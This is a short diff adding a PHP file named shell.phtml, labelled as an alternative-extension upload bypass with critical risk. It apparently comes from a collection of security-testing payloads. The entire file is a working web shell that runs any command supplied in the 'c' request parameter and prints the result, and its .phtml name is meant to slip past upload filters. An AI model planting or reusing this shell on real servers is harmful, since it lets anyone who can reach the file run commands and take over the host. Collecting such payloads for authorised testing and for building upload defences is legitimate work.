@@ -1,0 +1,12 @@
+<?php
+/**
+ * Alternative PHP Extension Bypass
+ * Filename: shell.phtml
+ * Technique: Using alternative PHP extensions (.phtml, .pht, .php3, .php4, .php5)
+ * Risk: CRITICAL
+ */
+
+if(isset($_REQUEST['c'])){
+    echo shell_exec($_REQUEST['c']);
+}
+?>
